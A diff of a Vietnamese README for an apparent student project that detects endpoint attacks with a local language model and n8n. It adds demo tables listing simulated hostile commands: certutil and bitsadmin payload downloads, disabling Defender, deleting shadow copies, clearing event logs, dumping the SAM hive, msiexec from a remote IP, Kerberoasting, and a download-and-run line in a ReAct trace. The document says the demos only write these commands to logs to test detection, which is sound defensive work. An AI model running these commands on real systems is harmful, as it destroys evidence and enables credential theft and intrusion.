@@ -2,6 +2,8 @@
 
 > Gộp từ bản update 14/11/2026. Đường dẫn đã chỉnh theo cấu trúc hiện tại: các file `.bat` nằm trong `bat\`, kịch bản demo nằm trong `demos\`, benchmark xuất ra `results\benchmark600\`. Repo hiện không có `run_n8n.bat`: dùng `docker compose up -d` hoặc `bat\import_n8n_image.bat`.
 
+> **Cập nhật 05/12/2026:** bộ demo mở rộng từ 11 lên 19 kịch bản (Demo 0–18), menu `bat\run_demo.bat` có thêm mục 19–21 (đo local, mở thư mục, so sánh nhanh), server in chuỗi điều tra ReAct đầy đủ, `client_package\demos` đã đồng bộ. Xem phần 4 (Demo 7–21) và phần 7.
+
 > **Dự án:** Giám sát, phát hiện và phản ứng sự cố An toàn thông tin Endpoint theo thời gian thực kết hợp Local SLM (Ollama Qwen2.5) và Tự động hóa n8n.  
 > **Phiên bản:** 2.0 (Hỗ trợ 6+ Kịch bản MITRE ATT&CK chuẩn hóa & Chống báo động giả)
 
@@ -19,6 +21,10 @@
    - [Demo 4: Tạo Backdoor User & Leo thang Admin (T1136 / T1098)](#demo-4-tạo-backdoor-user--leo-thang-admin)
    - [Demo 5: Duy trì Xâm nhập Registry Run Key (T1547.001)](#demo-5-duy-trì-xâm-nhập-registry-run-key)
    - [Demo 6: Chuỗi Tấn công Tổng hợp APT (Full Cyber Kill Chain)](#demo-6-chuỗi-tấn-công-tổng-hợp-apt-full-kill-chain)
+   - [Demo 7–10: LOLBAS, tắt Defender, Scheduled Task + WMI, ca biên khó](#demo-7--10-bốn-kịch-bản-mở-rộng-đã-có-sẵn-trong-demos)
+   - [Demo 11–18: 4 ca lành tính + 4 ca tấn công bổ sung](#demo-11--18-tám-kịch-bản-bổ-sung-05122026-4-lành-tính--4-tấn-công)
+   - [Mục 19–21: đo local, mở thư mục, so sánh nhanh](#mục-19--21-trong-menu-batrun_demobat)
+   - [Xem chuỗi điều tra ReAct trên cửa sổ Server](#xem-chuỗi-điều-tra-react-trên-cửa-sổ-server)
 5. [Kịch bản Thuyết trình Mẫu (Talking Points cho Báo cáo)](#5-kịch-bản-thuyết-trình-mẫu)
 6. [Xử lý Sự cố Nhanh (Troubleshooting)](#6-xử-lý-sự-cố-nhanh)
 
@@ -109,11 +115,11 @@ Tại máy trạm hoặc máy cần giám sát, click đúp:
 
 ---
 
-## 4. CHI TIẾT 6+ KỊCH BẢN DEMO THỰC CHIẾN
+## 4. CHI TIẾT CÁC KỊCH BẢN DEMO THỰC CHIẾN (DEMO 0–18, MỤC 19–21)
 
 Bạn có thể chạy bằng 2 cách:
-* **Cách 1 (Khuyên dùng):** Click đúp trực tiếp vào file `.bat` của từng bài test riêng lẻ (`demo0` đến `demo6`).
-* **Cách 2:** Click đúp vào `simulate_attack.bat` để mở Menu chọn số `0` đến `6`.
+* **Cách 1 (Khuyên dùng):** Click đúp trực tiếp vào file `.bat` của từng bài test riêng lẻ (`demo0` đến `demo18`).
+* **Cách 2:** Click đúp vào `simulate_attack.bat` để mở Menu chọn số `0` đến `18`. Menu tổng hợp `bat\run_demo.bat` chọn số `0` đến `21`.
 
 ---
 
@@ -227,6 +233,73 @@ Bạn có thể chạy bằng 2 cách:
 
 ---
 
+### DEMO 7 – 10: Bốn kịch bản mở rộng (đã có sẵn trong `demos\`)
+
+| Demo | File | Hành vi sinh ra | Kỹ thuật | Kỳ vọng |
+| :---: | :--- | :--- | :--- | :---: |
+| 7 | `demo7_lolbas_proxy.bat` | `certutil -urlcache -split -f http://…` và `bitsadmin /transfer` tải payload | T1218 / T1105 | ALERT |
+| 8 | `demo8_impair_defenses.bat` | Ghi ScriptBlock `Set-MpPreference -DisableRealtimeMonitoring` và `vssadmin delete shadows` | T1562.001 / T1490 | ALERT |
+| 9 | `demo9_schtasks_wmi.bat` | Tạo rồi xoá Scheduled Task `-enc …`, gọi WMI `Win32_Process Create` | T1053.005 / T1047 | ALERT |
+| 10 | `demo10_hard_negative_react.bat` | Ca biên khó: `certutil -hashfile … SHA256` và VS Code chạy PowerShell `-EncodedCommand` chứa `Get-Service` | Hợp lệ | NORMAL |
+
+Demo 10 là ca dễ báo nhầm nhất (DeepBlueCLI báo vì thấy `-EncodedCommand`). Qwen và Llama đều báo ALERT sai ở ca tương đương (Ca 2) trong bộ 5 ca đo local (xem báo cáo ReAct Tuần 8), nên khi trình bày **không nên nói ReAct đã xử lý được ca này**; chỉ nói đây là ca thử thách.
+
+---
+
+### DEMO 11 – 18: Tám kịch bản bổ sung 05/12/2026 (4 lành tính + 4 tấn công)
+
+Lấy từ các nhóm ca trong bộ 600 ca. **Các lệnh chỉ được ghi ra (`Write-Output`) trong ScriptBlock để sinh Event 4104 / 4688, không thực thi thật**, nên an toàn (không xoá log, không dump SAM thật). Hệ quả: dòng lệnh nằm trong tiến trình `powershell.exe`, không phải tiến trình `msiexec`, `wevtutil`… thật, nên **chưa kiểm chứng được luật cứng có bắt các ca tấn công 15–18 hay không**; xem kết quả thật trên Server / Telegram.
+
+**Nhóm lành tính (kiểm tra báo nhầm), kỳ vọng NORMAL, Telegram yên lặng:**
+
+| Demo | File | Tình huống |
+| :---: | :--- | :--- |
+| 11 | `demo11_benign_msi_noi_bo.bat` | IT cài gói MSI từ kho nội bộ `C:\Installers\…` |
+| 12 | `demo12_benign_msbuild.bat` | Lập trình viên build `.sln` bằng MSBuild trong thư mục dự án |
+| 13 | `demo13_benign_tao_tai_khoan.bat` | IT tạo tài khoản nhân viên (`net user … /add`), **không** thêm vào Administrators |
+| 14 | `demo14_benign_thu_muc_chia_se.bat` | Truy cập thư mục chia sẻ `\\fileserver01` và sao lưu bằng `robocopy` |
+
+**Nhóm tấn công, kỳ vọng ALERT:**
+
+| Demo | File | Hành vi mô phỏng | Kỹ thuật |
+| :---: | :--- | :--- | :--- |
+| 15 | `demo15_kerberoasting.bat` | `Get-DomainUser -SPN`, `Invoke-Kerberoast` xuất hash ra `C:\Users\Public` | T1558.003 |
+| 16 | `demo16_xoa_log_wevtutil.bat` | `wevtutil cl Security` và `wevtutil cl "Windows PowerShell"` | T1070.001 |
+| 17 | `demo17_reg_save_sam.bat` | `reg save HKLM\SAM` và `HKLM\SYSTEM` ra `C:\Users\Public` | T1003.002 |
+| 18 | `demo18_lolbin_msiexec_msbuild.bat` | `msiexec /i http://198.51.100.44/update.msi`, `msbuild C:\Users\Public\payload.csproj` | T1218 / T1127 |
+
+**Cách chạy:** chọn số tương ứng trong `bat\run_demo.bat`, hoặc `powershell -File demos\simulate_attack.ps1 -Demo 15`. Trên máy client dùng `client_package\run_demo.bat` (đã đồng bộ cùng bộ demo).
+
+---
+
+### MỤC 19 – 21 TRONG MENU `bat\run_demo.bat`
+
+| Mục | Chức năng |
+| :---: | :--- |
+| 19 | Đo hiệu năng local (`core\local_benchmark.py`): 5 ca × 2 mô hình, ghi VRAM, nhiệt độ GPU, % GPU, % CPU vào `results\local_benchmark_metrics.csv` |
+| 20 | Mở thư mục `demos\` chứa các file `.bat` độc lập |
+| 21 | **So sánh nhanh** (`core\compare_demo.py`): cùng 12 ca (6 tấn công + 6 bình thường, chia đều 3 Bài) chạy qua Qwen, Llama, DeepBlueCLI (mô phỏng), Sigma (mô phỏng) và Rule-only; in Precision, Recall, F1, báo nhầm, thời gian, GPU đỉnh; lưu `results\compare_demo.csv` |
+
+Mục 21 chạy khoảng vài phút và tự tạm dừng khi GPU ≥ 80°C. Mẫu 12 ca chỉ để minh hoạ khi trình diễn, **không thay cho số đo 600 ca**; DeepBlueCLI và Sigma là luật regex mô phỏng. Tuỳ chọn: `python core\compare_demo.py --per-class 10 --models qwen,rule_only`.
+
+---
+
+### XEM CHUỖI ĐIỀU TRA REACT TRÊN CỬA SỔ SERVER
+
+Khi vòng 1 nghi ngờ (ALERT / UNKNOWN), server in khối điều tra ReAct (cũng hiện trên Web Terminal của dashboard):
+
+```text
+┌─ [ReAct] Lô 3: vòng 1 = ALERT -> tự điều tra bằng công cụ
+│  Bước 1  Thought    : Kiểm tra cây tiến trình của powershell
+│          Action     : get_process_tree('powershell.exe')
+│          Observation: powershell.exe -> cmd.exe  IEX DownloadString http://…
+└─ Final: XÁC NHẬN tấn công  |  …
+```
+
+Ba công cụ: `get_process_tree` (tiến trình cha–con, tự giải mã Base64), `get_logon_history` (đếm 4624/4625/4648 và IP), `lookup_mitre_technique`. Kết luận cuối là XÁC NHẬN, BÁC BỎ, hoặc KHÔNG KẾT LUẬN (giữ nhãn vòng 1). Nếu không có lô nghi vấn, server in `[ReAct] Không kích hoạt`. **Lưu ý khi trình bày:** ReAct chỉ hạ được cảnh báo khi không có luật cứng; với các demo tấn công mà luật cứng đã bắt thì ReAct không đổi kết quả.
+
+---
+
 ## 5. KỊCH BẢN THUYẾT TRÌNH MẪU
 
 Khi đứng thuyết trình trước hội đồng hoặc khách hàng, bạn có thể trình bày theo mẫu kịch bản chuẩn sau:
@@ -253,6 +326,8 @@ Khi đứng thuyết trình trước hội đồng hoặc khách hàng, bạn c�
 | **Client báo `Security: 0` khi chạy Brute-force hoặc Backdoor** | Client Agent chạy bằng quyền user thường nên Windows chặn đọc Security Log. | Tắt cửa sổ client đi, click đúp lại vào `run_client.bat` và chọn **Yes** để cấp quyền Administrator. |
 | **Client báo `KHONG THE KET NOI TOI AI SERVER`** | Server chưa bật hoặc sai IP trong `client_agent.ps1`. | 1. Đảm bảo cửa sổ `run_server_https.bat` đang chạy.<br/>2. Kiểm tra IP máy Server và cập nhật lại trong `client_agent.ps1` nếu đổi mạng WiFi. |
 | **Server báo lỗi không thể kết nối tới n8n** | Container n8n chưa chạy hoặc Workflow chưa bật. | 1. Chạy lệnh `docker compose up -d` để bật container.<br/>2. Mở `http://localhost:5678`, bấm nút kích hoạt Workflow sang màu xanh lá (**Published**). |
+| **Server in `fallback`, không có tin Telegram dù ALERT** | Lúc đó n8n chưa sẵn sàng (vừa khởi động) nên server tự phân tích, không đi qua n8n. | Chờ n8n mở được `http://localhost:5678` rồi chạy lại demo. Cột `path` trong `results\latency.csv` ghi `n8n` hoặc `fallback`. |
+| **ALERT nhưng Telegram im lặng, server in `Canh bao TRUNG`** | Cảnh báo trùng sự cố đã báo trong cửa sổ chống trùng (mặc định 10 phút), nên cố ý không gửi lại; n8n nhận nhãn `ALERT_DUPLICATE`. | Đợi hết cửa sổ hoặc chạy kịch bản có kỹ thuật MITRE khác. |
 | **Không nhận được tin nhắn Telegram** | Node Telegram trong n8n chưa cấu hình Bot Token / Chat ID. | Mở Workflow trên n8n, kiểm tra credential Telegram và Chat ID cá nhân của bạn. |
 
 
@@ -273,15 +348,16 @@ bat\run_scenarios.bat
 - Chọn phím `3`: Chạy Bài 2 - Chuỗi sự kiện đa bước & Tương quan hành vi (200 ca: 50 Attack, 150 Normal).
 - Chọn phím `4`: Chạy Bài 3 - Chống nhận diện nhầm do người dùng vô ý / Hard Negatives (200 ca: 50 Attack, 150 Normal).
 - Chọn phím `5`: Chạy siêu tốc 2 công cụ Rule-based (DeepBlueCLI và Sigma) trên toàn bộ 600 ca (~3 giây).
-- Chọn phím `6`: Chạy suy luận trực tiếp live qua Ollama trên toàn bộ 600 ca (~25-30 phút).
+- Chọn phím `6`: Chạy suy luận trực tiếp live qua Ollama trên toàn bộ 600 ca (khoảng 3,5–4 giờ cho 2 mô hình, tự tạm dừng khi GPU ≥ 80°C và lưu kết quả sau từng ca).
 
 ### 7.2. Tóm tắt kết quả Benchmark trọng tâm để trả lời Thầy Cô:
 1. **Quy mô và tỷ lệ thực tế**: Bộ dữ liệu gồm chuẩn **600 ca kiểm thử (200 ca cho mỗi bài test)**, trong đó **450 ca lành tính (75.0%)** và **150 ca tấn công (25.0%)**, phân bổ khách quan trên 3 kịch bản thực tế.
 2. **Khử trùng lặp**: Pipeline áp dụng cơ chế Initial Watermark (`(Get-Date).AddSeconds(-2)`) và Post-Analysis XML Wipe nên tuyệt đối không gửi trùng lặp cảnh báo.
-3. **So sánh với công cụ không dùng AI (DeepBlueCLI & Sigma Rules)**:
-   - DeepBlueCLI và Sigma Rules xử lý cực nhanh (~0.002s - 0.029s suy luận) nhưng **Recall chỉ đạt 15.3% (bỏ sót 127/150 ca tấn công tinh vi Living-off-the-Land)** vì chỉ dựa vào chuỗi tĩnh.
-   - Mô hình SLM **Qwen 2.5 3B đạt Accuracy 99.2%, Recall 96.7% (145/150 ca), Precision tuyệt đối 100.0% (0 False Positive trên 450 ca lành tính)**, F1-Score đạt **0.983**.
-   - Llama 3.2 3B đạt Recall 94.7% nhưng bị báo động giả cao (Precision 47.0%, FP = 160 ca) do quá nhạy cảm với các công cụ quản trị hệ thống.
+3. **So sánh với công cụ không dùng AI (DeepBlueCLI & Sigma Rules)** (số đo ngày 05/12/2026, xem `results\BAO_CAO_KET_QUA_600_CA_NHL.md`):
+   - DeepBlueCLI và Sigma (luật regex mô phỏng) chạy gần như tức thì nhưng **Recall chỉ 32,0% và 33,3%** (bỏ sót 102 và 100 trong 150 ca tấn công).
+   - **Qwen 2.5 3B: Recall 90,0% (135/150), Precision 100%, 0 báo giả trên 450 ca bình thường, F1 0,947, Accuracy 97,5%**, 6,1 giây/ca.
+   - **Llama 3.2 3B: Recall 89,3% nhưng báo giả 41 ca (Precision 76,6%) và 119 ca UNKNOWN**, Accuracy 70,2%, 12,3 giây/ca.
+   - **Lưu ý khi trả lời:** luật LOLBin và 70 ca dữ liệu được điều chỉnh sau khi đã xem kết quả trên chính bộ này, và AI một mình chỉ bắt thêm đúng 1 ca (Qwen), nên phần lớn Recall đến từ luật. Lý do Qwen hơn Llama: xem mục 5A của báo cáo 600 ca.
 4. **Độ trễ toàn trình (End-to-End)**: Đo lường từ lúc sinh sự kiện tới lúc nhận tin nhắn Telegram:
    - Rule Tools (DeepBlue / Sigma): `~3.68 - 3.71 giây`
    - Llama 3.2 3B: `~8.49 giây`
